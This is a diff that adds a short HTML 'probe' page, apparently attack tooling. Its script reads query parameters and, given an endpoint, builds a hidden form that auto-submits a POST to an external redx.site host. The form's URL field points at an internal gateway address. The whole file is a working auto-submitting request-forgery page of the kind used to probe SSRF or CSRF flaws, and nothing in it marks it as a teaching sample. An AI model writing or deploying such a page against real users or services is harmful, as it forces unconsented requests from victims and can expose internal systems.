@@ -1,0 +1,6 @@
+<!doctype html><meta charset="utf-8"><title>probe</title><body><pre id="out">boot</pre><script>
+const q=new URLSearchParams(location.search);
+const ep=q.get('ep'); const target=q.get('target')||'http://gateway.blackwood13.local';
+if(!ep){out.textContent='SEARCH='+location.search+'\nHASH='+location.hash}
+else{const f=document.createElement('form');f.method='POST';f.action='https://df9b5fc6-ec33-41dc-8252-72bf1021b152.redx.site'+ep;const i=document.createElement('input');i.name='url';i.value=target;f.append(i);document.body.append(f);out.textContent='posting '+f.action+' target '+target;setTimeout(()=>f.submit(),100)}
+</script></body>
